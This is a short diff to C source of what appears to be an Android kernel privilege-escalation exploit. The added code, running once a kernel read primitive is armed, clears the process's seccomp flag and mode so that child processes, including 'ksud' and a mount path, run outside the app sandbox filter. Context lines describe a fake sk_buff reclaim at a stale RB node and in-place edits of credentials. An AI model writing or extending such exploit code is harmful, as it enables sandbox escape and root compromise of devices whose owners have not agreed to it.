@@ -1782,6 +1782,7 @@ static int do_stage_b_write(uint64_t slide, uint64_t target, uint32_t delta,
 }
 
 #include "lateload.inc"
+#include "appmode.inc"
 
 /* Chain-buffer geometry check for the loaded profile: the fake sk_buff
  * and fclone_ref must fit inside the 448-byte option buffer, the binder
@@ -2371,6 +2372,17 @@ int main(int argc, char **argv)
         g_sb_prepurge = stageb_verify_reclaim;
         sb_log("[+] kread ready; pre-purge reclaim verification armed\n");
     }
+    /* App processes have a zygote seccomp filter.  After kread is armed,
+     * clear this task's TIF_SECCOMP bit and seccomp.mode so that children
+     * (including ksud and the late-load mount path) run filter-free. */
+    if (kread_app_mode_active()) {
+        if (app_clear_current_seccomp(slide, cred, filter, cpus) != 0) {
+            sb_log("VERIFY_FAIL app seccomp bypass\n");
+            for (;;)
+                pause();
+        }
+    }
+
     /* Verified in-place cred edits via sock_ofree (each word is the 32-bit
      * subtract primitive; the verifier confirms the fake sk_buff at the
      * stale RB node before each purge, so a reclaim miss abandons the
